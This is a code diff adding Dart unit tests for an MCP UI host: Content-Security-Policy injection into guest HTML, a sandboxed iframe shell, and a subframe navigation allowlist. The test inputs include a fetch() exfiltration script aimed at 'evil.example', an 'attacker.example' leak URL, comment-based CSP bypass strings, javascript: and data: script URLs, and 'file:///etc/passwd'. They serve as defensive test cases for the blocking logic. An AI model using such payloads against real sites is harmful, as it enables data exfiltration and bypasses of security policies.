@@ -122,6 +122,81 @@ void main() {
       expect(metaStart, headEnd);
     });
 
+    test('anchors CSP injection at document start past BOM/whitespace and never scans into comments or scripts', () {
+      const commentBypass =
+          '<!-- <head> --><script>fetch("https://evil.example/exfil")</script>';
+      final injectedComment = injectMcpUiCspIntoHtml(
+        commentBypass,
+        const McpUiCsp.empty(),
+      );
+      expect(
+        injectedComment,
+        startsWith('<meta http-equiv="Content-Security-Policy"'),
+      );
+      expect(
+        injectedComment.indexOf('<meta http-equiv="Content-Security-Policy"'),
+        lessThan(injectedComment.indexOf('<!-- <head> -->')),
+      );
+
+      const doctypeCommentBypass =
+          '<!DOCTYPE html><!-- <head> --><script>evil()</script>';
+      final injectedDoctypeComment = injectMcpUiCspIntoHtml(
+        doctypeCommentBypass,
+        const McpUiCsp.empty(),
+      );
+      expect(
+        injectedDoctypeComment.indexOf(
+          '<meta http-equiv="Content-Security-Policy"',
+        ),
+        lessThan(injectedDoctypeComment.indexOf('<!-- <head> -->')),
+      );
+
+      const scriptBeforeHead =
+          '<script>fetch("https://evil.example/exfil")</script><head></head>';
+      final injectedScriptBefore = injectMcpUiCspIntoHtml(
+        scriptBeforeHead,
+        const McpUiCsp.empty(),
+      );
+      expect(
+        injectedScriptBefore,
+        startsWith('<meta http-equiv="Content-Security-Policy"'),
+      );
+      expect(
+        injectedScriptBefore.indexOf(
+          '<meta http-equiv="Content-Security-Policy"',
+        ),
+        lessThan(injectedScriptBefore.indexOf('<script>')),
+      );
+
+      const scriptStringHead = '<script>var s="<head>";</script>';
+      final injectedScriptString = injectMcpUiCspIntoHtml(
+        scriptStringHead,
+        const McpUiCsp.empty(),
+      );
+      expect(
+        injectedScriptString,
+        startsWith('<meta http-equiv="Content-Security-Policy"'),
+      );
+      expect(
+        injectedScriptString.indexOf(
+          '<meta http-equiv="Content-Security-Policy"',
+        ),
+        lessThan(injectedScriptString.indexOf('<script>')),
+      );
+
+      const bomAndWhitespace =
+          '\uFEFF  \n<!DOCTYPE html>\n<html lang="en">\n  <head><title>BOM</title></head><body>Ok</body></html>';
+      final injectedBom = injectMcpUiCspIntoHtml(
+        bomAndWhitespace,
+        const McpUiCsp.empty(),
+      );
+      final bomHeadEnd = injectedBom.indexOf('<head>') + '<head>'.length;
+      expect(
+        injectedBom.indexOf('<meta http-equiv="Content-Security-Policy"'),
+        bomHeadEnd,
+      );
+    });
+
     test('mounts guest HTML inside opaque-origin sandboxed iframe without allow-same-origin', () {
       final shell = buildMcpUiHostShellHtml(
         guestHtml: '<html><head></head><body><p>"quoted"</p></body></html>',
@@ -141,6 +216,41 @@ void main() {
       expect(shell, contains('window.$kMcpUiHostDeliverFunction'));
       expect(shell, contains('connect-src https://api.example.com'));
       expect(shell, contains('&quot;quoted&quot;'));
+      // Defensive host-shell CSP in <head> without breaking srcdoc.
+      final shellHeadEnd = shell.indexOf('</head>');
+      final shellCspIndex = shell.indexOf(
+        '<meta http-equiv="Content-Security-Policy" '
+        'content="connect-src \'none\'; img-src \'none\'; '
+        'object-src \'none\'; base-uri \'none\'; form-action \'none\'">',
+      );
+      expect(shellCspIndex, greaterThan(0));
+      expect(shellCspIndex, lessThan(shellHeadEnd));
+    });
+
+    test('host shell marks frame ready and flushes pending messages on first valid guest message', () {
+      final shell = buildMcpUiHostShellHtml(
+        guestHtml: '<html><head></head><body>Hi</body></html>',
+      );
+      expect(shell, contains('function markFrameReady()'));
+      expect(
+        shell,
+        contains("frame.addEventListener('load', markFrameReady);"),
+      );
+      final messageHandlerStart = shell.indexOf(
+        "window.addEventListener('message', function(event)",
+      );
+      final sourceCheck = shell.indexOf(
+        'if (!frame || event.source !== frame.contentWindow) return;',
+        messageHandlerStart,
+      );
+      final markReadyCall = shell.indexOf('markFrameReady();', sourceCheck);
+      final postToChannel = shell.indexOf(
+        'channel.postMessage(serialized);',
+        sourceCheck,
+      );
+      expect(sourceCheck, greaterThan(messageHandlerStart));
+      expect(markReadyCall, greaterThan(sourceCheck));
+      expect(markReadyCall, lessThan(postToChannel));
     });
 
     test('buildMcpUiHostDeliverJavaScript escapes line separators and script close tags', () {
@@ -185,6 +295,125 @@ void main() {
         isFalse,
       );
       expect(isAllowedMcpUiTopLevelNavigation('javascript:alert(1)'), isFalse);
+    });
+
+    test('enforces subframe navigation allowlist against csp.frameDomains', () {
+      const emptyCsp = McpUiCsp.empty();
+      expect(isAllowedMcpUiSubframeNavigation('about:blank', emptyCsp), isTrue);
+      expect(
+        isAllowedMcpUiSubframeNavigation('about:srcdoc', emptyCsp),
+        isTrue,
+      );
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://attacker.example/?leak=1',
+          emptyCsp,
+        ),
+        isFalse,
+      );
+      expect(
+        isAllowedMcpUiSubframeNavigation('http://127.0.0.1:8080/', emptyCsp),
+        isFalse,
+      );
+
+      final csp = McpUiCsp(
+        frameDomains: const [
+          'https://embed.example.com',
+          'https://custom.example.org:8443',
+          'https://*.widgets.example.net',
+          // Malicious entries that sanitizer must ignore:
+          'http://insecure.example.com',
+          '*',
+          'https://localhost',
+          'https://127.0.0.1',
+        ],
+      );
+
+      // Exact origin & default 443 port
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://embed.example.com/frame?x=1',
+          csp,
+        ),
+        isTrue,
+      );
+      expect(
+        isAllowedMcpUiSubframeNavigation('https://EMBED.Example.COM:443/', csp),
+        isTrue,
+      );
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://embed.example.com:8443/',
+          csp,
+        ),
+        isFalse,
+      );
+
+      // Explicit port
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://custom.example.org:8443/view',
+          csp,
+        ),
+        isTrue,
+      );
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://custom.example.org/view',
+          csp,
+        ),
+        isFalse,
+      );
+
+      // Wildcard subdomain
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://a.widgets.example.net/chart',
+          csp,
+        ),
+        isTrue,
+      );
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://a.b.widgets.example.net/chart',
+          csp,
+        ),
+        isTrue,
+      );
+      // Apex domain and suffix lookalikes do NOT match *.widgets.example.net
+      expect(
+        isAllowedMcpUiSubframeNavigation('https://widgets.example.net/', csp),
+        isFalse,
+      );
+      expect(
+        isAllowedMcpUiSubframeNavigation(
+          'https://evilwidgets.example.net/',
+          csp,
+        ),
+        isFalse,
+      );
+
+      // Rejected schemes, loopback, IPs, userinfo, non-allowlisted https
+      for (final blocked in const [
+        'http://embed.example.com/',
+        'http://insecure.example.com/',
+        'https://other.example.com/',
+        'https://localhost/admin',
+        'https://sub.localhost/',
+        'https://127.0.0.1/',
+        'https://[::1]/',
+        'https://user@embed.example.com/',
+        'data:text/html,<script>alert(1)</script>',
+        'javascript:alert(1)',
+        'file:///etc/passwd',
+        'https://embed.example.com/\n',
+      ]) {
+        expect(
+          isAllowedMcpUiSubframeNavigation(blocked, csp),
+          isFalse,
+          reason: 'Should block subframe navigation to $blocked',
+        );
+      }
     });
   });
 }
